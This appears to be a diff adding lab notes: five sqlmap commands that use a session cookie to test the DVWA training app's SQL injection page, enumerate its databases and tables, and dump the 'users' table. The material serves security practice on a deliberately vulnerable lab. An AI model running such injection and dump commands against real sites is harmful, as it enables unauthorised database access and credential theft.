@@ -1,0 +1,5 @@
+sqlmap -u "URL" --cookie="security=low; PHPSESSID=ID" --batch
+sqlmap -u "http://192.168.56.102/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \--cookie="security=low; PHPSESSID=c586130f2dc681740681a97d217ef716" \--batch
+sqlmap -u "http://192.168.56.102/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \--cookie="security=low; PHPSESSID=c586130f2dc681740681a97d217ef716"\ --batch --dbs
+sqlmap -u "http://192.168.56.102/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \--cookie="security=low; PHPSESSID=c586130f2dc681740681a97d217ef716"\ --batch -D dvwa --tables
+sqlmap -u "http://192.168.56.102/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \--cookie="security=low; PHPSESSID=c586130f2dc681740681a97d217ef716"\--batch -D dvwa -T users --dump
